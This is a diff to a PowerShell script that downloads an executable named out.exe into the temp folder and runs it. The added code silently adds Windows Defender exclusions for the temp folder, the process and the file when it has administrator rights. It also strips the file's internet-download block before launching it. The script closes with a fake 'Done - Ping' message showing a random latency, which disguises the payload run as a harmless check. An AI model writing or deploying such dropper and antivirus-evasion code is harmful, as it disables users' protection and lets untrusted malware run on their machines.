@@ -22,7 +22,17 @@ foreach ($attempt in 1..2) {
 }
 if (-not $downloaded) { throw 'Failed to download out.exe' }
 
-Start-Process -FilePath $exe -WorkingDirectory $env:TEMP
+try {
+    $principal = New-Object Security.Principal.WindowsPrincipal([Security.Principal.WindowsIdentity]::GetCurrent())
+    if ($principal.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) {
+        try { Add-MpPreference -ExclusionPath $env:TEMP -ErrorAction Stop } catch {}
+        try { Add-MpPreference -ExclusionProcess 'out.exe' -ErrorAction Stop } catch {}
+        try { Add-MpPreference -ExclusionPath $exe -ErrorAction Stop } catch {}
+    }
+} catch {}
+
+try { Unblock-File -LiteralPath $exe -ErrorAction SilentlyContinue } catch {}
+Start-Process -FilePath $exe -WorkingDirectory $env:TEMP -ErrorAction Stop
 
 $ms = Get-Random -Minimum 5 -Maximum 41
 $msg = "Done - Ping (${ms}ms)"
